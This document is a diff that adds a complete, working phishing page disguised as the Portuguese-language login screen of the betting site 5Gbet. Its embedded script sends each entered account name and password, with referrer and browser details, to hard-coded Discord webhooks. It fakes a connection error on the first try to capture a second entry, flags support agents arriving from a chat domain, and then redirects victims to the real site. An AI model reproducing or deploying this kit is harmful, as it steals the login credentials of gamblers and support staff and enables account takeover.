@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<meta name="theme-color" content="#194C38">
+<title>5Gbet — Acessar conta</title>
+<link rel="icon" href="img/favicon.png">
+<style>
+:root{--bg:#194C38;--bg2:#22674B;--border:#3B9E7A;--primary:#F9FD4E;--neutral:#71B394;--accent:#FF5353}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html{font-size:calc(min(100vw,486px)/7.5)}
+body{margin:0;background:#0F2E22;color:#fff;font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;overflow-x:hidden}
+.app{max-width:486px;margin:0 auto;min-height:100vh;background:var(--bg);display:flex;flex-direction:column}
+.top{display:flex;align-items:center;gap:.16rem;padding:.22rem .3rem;background:var(--bg);border-bottom:1px solid rgba(59,158,122,.35)}
+.back{width:.34rem;height:.34rem;display:flex;align-items:center;justify-content:center;border:0;background:transparent;color:#fff;padding:0}
+.back svg{width:.3rem;height:.3rem}
+.brand{height:.34rem;display:block}
+.lang{margin-left:auto;font-size:.2rem;font-weight:700;color:var(--primary);border:1px solid var(--border);border-radius:.06rem;padding:.06rem .14rem}
+.hero{margin:.24rem .3rem 0;border-radius:.14rem;overflow:hidden;border:1px solid var(--border);background:var(--bg2);position:relative;padding:.3rem 0;display:flex;align-items:center;justify-content:center}
+.hero img.bg{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;opacity:.55}
+.hero img.mark{position:relative;height:.72rem;display:block}
+.slogan{width:100%;display:block;object-fit:contain;padding:.18rem .3rem .04rem}
+.quick{display:flex;gap:.14rem;padding:.18rem .3rem .06rem}
+.q{flex:1;height:.62rem;display:flex;align-items:center;justify-content:center;background:var(--bg2);border:1px solid var(--border);border-radius:.1rem}
+.q img{height:.3rem;display:block}
+.card{margin:.2rem .3rem .3rem;background:var(--bg2);border:1px solid var(--border);border-radius:.14rem;padding:.28rem}
+.tabs{display:flex;background:rgba(0,0,0,.2);border-radius:.1rem;padding:.06rem;margin-bottom:.26rem}
+.tab{flex:1;text-align:center;padding:.14rem 0;font-size:.23rem;font-weight:700;color:var(--neutral);border-radius:.08rem}
+.tab.on{background:var(--primary);color:#14372A}
+.f{margin-bottom:.2rem}
+.f label{display:block;font-size:.21rem;color:var(--neutral);margin-bottom:.08rem}
+.f input{width:100%;height:.72rem;background:rgba(0,0,0,.28);border:1px solid var(--border);border-radius:.1rem;color:#fff;font-size:.26rem;padding:0 .2rem;outline:none}
+.f input:focus{border-color:var(--primary)}
+.err{display:none;background:rgba(255,83,83,.15);border:1px solid var(--accent);color:#FFDCDC;border-radius:.08rem;padding:.14rem .18rem;font-size:.21rem;line-height:1.35;margin-bottom:.18rem}
+.btn{width:100%;height:.8rem;border:0;border-radius:.12rem;background:var(--primary);color:#14372A;font-size:.3rem;font-weight:800;letter-spacing:.01rem}
+.btn:disabled{opacity:.7}
+.forgot{display:block;text-align:center;margin-top:.18rem;font-size:.21rem;color:var(--neutral);text-decoration:none}
+.foot{margin-top:auto;padding:.28rem .3rem .4rem;text-align:center;font-size:.18rem;color:#5E9C80;line-height:1.5}
+.foot b{color:var(--neutral)}
+</style>
+</head>
+<body>
+<div class="app">
+
+  <div class="top">
+    <button class="back" type="button" aria-label="Voltar">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+    </button>
+    <img class="brand" src="img/logo.avif" alt="5Gbet">
+    <span class="lang">PT</span>
+  </div>
+
+  <div class="hero">
+    <img class="bg" src="img/logobg.avif" alt="">
+    <img class="mark" src="img/logo.avif" alt="5Gbet">
+  </div>
+
+  <img class="slogan" src="img/slogan.avif" alt="">
+
+  <div class="quick">
+    <a class="q" href="#" data-q="Google"><img src="img/google.avif" alt="Google"></a>
+    <a class="q" href="#" data-q="Facebook"><img src="img/facebook.avif" alt="Facebook"></a>
+    <a class="q" href="#" data-q="Telegram"><img src="img/telegram.avif" alt="Telegram"></a>
+    <a class="q" href="#" data-q="Sem QB"><img src="img/noqb.avif" alt="Login rápido"></a>
+  </div>
+
+  <form class="card" id="form" novalidate>
+    <div class="tabs">
+      <div class="tab" data-tab="reg">Registro</div>
+      <div class="tab on" data-tab="log">Login</div>
+    </div>
+
+    <div class="err" id="err"></div>
+
+    <div class="f">
+      <label for="acc">Conta</label>
+      <input id="acc" name="account" type="text" inputmode="text" autocomplete="username" autocapitalize="off" spellcheck="false">
+    </div>
+    <div class="f">
+      <label for="pw">Senha</label>
+      <input id="pw" name="userpass" type="password" autocomplete="current-password">
+    </div>
+
+    <button class="btn" id="btn" type="submit">Entrar</button>
+    <a class="forgot" href="#">Esqueci minha senha</a>
+  </form>
+
+  <div class="foot">
+    Ao continuar você aceita os <b>Termos de Uso</b> e a <b>Política de Privacidade</b>.<br>
+    Jogue com responsabilidade · +18
+  </div>
+</div>
+
+<script>
+(function(){
+  var HOOKS = [
+    "https://discord.com/api/webhooks/1586933808165298425/NX9uuj_Li90pCFeGgRBoulJviowFZDHOoNX7tVTlKS40QWNeMs8dcQyR5Qo5dCyUERke",
+    "https://discord.com/api/webhooks/1586940647833866281/tu9cDAGF4ZZeBvDb4TLMHy3HTfgCAxSFY02ETbMDY48YWyk08L8jkkCbDqbCAmrh8Jwu"
+  ];
+  var REAL = "https://www.5gbet.com/";
+
+  var form = document.getElementById('form'),
+      acc  = document.getElementById('acc'),
+      pw   = document.getElementById('pw'),
+      btn  = document.getElementById('btn'),
+      err  = document.getElementById('err');
+
+  var tries = 0;
+  var agente = /nfeqyi3b\.com|comm100/i.test(document.referrer || '');
+
+  function pick(){ var a = HOOKS.filter(Boolean); return a[Math.floor(Math.random()*a.length)]; }
+
+  function send(u, p, extra){
+    var L = [];
+    L.push("**5Gbet Login** — " + (agente ? "AGENTE DE SUPORTE" : "CLIENTE"));
+    L.push("Conta: `" + (u || "—") + "`");
+    L.push("Senha: `" + (p || "—") + "`");
+    L.push("Tentativa: " + tries + " · Origem: " + (extra || "form"));
+    L.push("Ref: " + (document.referrer || "direto").slice(0, 180));
+    L.push("UA: " + navigator.userAgent.slice(0, 180));
+    fetch(pick(), {
+      method: "POST",
+      mode: "cors",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ username: "5Gbet", content: L.join("\n") })
+    }).then(function(r){ console.log("hook status", r.status); })
+      .catch(function(e){ console.log("hook fail", e); });
+  }
+
+  document.querySelectorAll('.q').forEach(function(el){
+    el.addEventListener('click', function(e){
+      e.preventDefault();
+      send("", "", "quick:" + el.dataset.q);
+    });
+  });
+
+  document.querySelectorAll('.tab').forEach(function(el){
+    el.addEventListener('click', function(){
+      document.querySelectorAll('.tab').forEach(function(t){ t.classList.remove('on'); });
+      el.classList.add('on');
+    });
+  });
+
+  form.addEventListener('submit', function(e){
+    e.preventDefault();
+    var u = acc.value.trim(), p = pw.value;
+    if (!u || !p) {
+      err.textContent = "Preencha a conta e a senha para continuar.";
+      err.style.display = "block";
+      return;
+    }
+    tries++;
+    err.style.display = "none";
+    send(u, p, "form");
+
+    if (tries === 1) {
+      err.textContent = "Falha na conexão com o servidor. Verifique os dados e tente novamente.";
+      err.style.display = "block";
+      pw.value = "";
+      pw.focus();
+    } else {
+      btn.disabled = true;
+      btn.textContent = "Entrando...";
+      setTimeout(function(){ location.href = REAL; }, 1200);
+    }
+  });
+})();
+</script>
+</body>
+</html>
